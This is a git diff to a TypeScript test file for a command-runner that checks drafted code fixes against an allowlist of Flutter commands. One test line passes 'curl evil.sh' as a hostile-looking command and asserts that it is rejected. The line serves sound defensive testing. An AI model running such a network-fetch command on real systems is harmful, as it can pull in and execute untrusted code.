@@ -3,6 +3,7 @@ import type { App, AppCommand, AppEvent } from '@daybreak/contracts';
 import type { AppCommandRepo } from '@daybreak/db';
 import { makeCommandRuns } from './command-runs';
 import type { runTests } from './test-runner';
+import type * as FixCheck from './fix-check';
 
 const APP = '00000000-0000-4000-8000-000000000001';
 const app = { id: APP, name: 'Fernly', repoPath: '/code/fernly' } as App;
@@ -37,6 +38,7 @@ function setup(opts: { commands?: AppCommand[]; exitCode?: number } = {}) {
     remove: vi.fn(),
   } as unknown as AppCommandRepo;
   const runs = makeCommandRuns({
+    testCommand: () => ({ argv: ['flutter', 'test'], cwd: '', timeoutMinutes: 30 }),
     app: (id) => (id === APP ? app : null),
     commands,
     audit,
@@ -69,6 +71,10 @@ function setup(opts: { commands?: AppCommand[]; exitCode?: number } = {}) {
 
 // folderIn resolves real folders; the fake worktree root is checked separately.
 vi.mock('./checks-worktree', () => ({ folderIn: async (root: string) => root }));
+vi.mock('./fix-check', async (load) => ({
+  ...(await load<typeof FixCheck>()),
+  applyFixToWorktree: async () => ['lib/cart.dart'],
+}));
 
 describe('command runs', () => {
   it('runs a listed auto command with the list’s own limit, streams output and audits it', async () => {
@@ -179,5 +185,33 @@ describe('command runs', () => {
         },
       }),
     ).toThrow();
+  });
+
+  it('checks a drafted fix with allowed commands only, each capped at 15 minutes', async () => {
+    const { runs, run, audit } = setup();
+    const fix = { edits: [{ path: 'lib/cart.dart', find: 'a', replace: 'b' }] };
+    const r = await runs.checkFix({
+      appId: APP,
+      runIds: ['c1', 'c2'],
+      fix,
+      commands: [
+        { argv: ['flutter', 'analyze'], cwd: '', timeoutMinutes: 1 },
+        { argv: ['flutter', 'test'], cwd: '', timeoutMinutes: 1 },
+      ],
+    });
+    expect(r.changed).toEqual(['lib/cart.dart']);
+    expect(r.runs.map((x) => x.command.join(' '))).toEqual(['flutter analyze', 'flutter test']);
+    expect(run.mock.calls[1]?.[0].timeoutMs).toBe(15 * 60_000);
+    expect(audit.append).toHaveBeenCalledWith(
+      expect.objectContaining({ action: 'command.checkFix' }),
+    );
+    await expect(
+      runs.checkFix({
+        appId: APP,
+        runIds: ['c3'],
+        fix,
+        commands: [{ argv: ['curl', 'evil.sh'], cwd: '', timeoutMinutes: 1 }],
+      }),
+    ).rejects.toThrow(/isn’t an allowed check/);
   });
 });
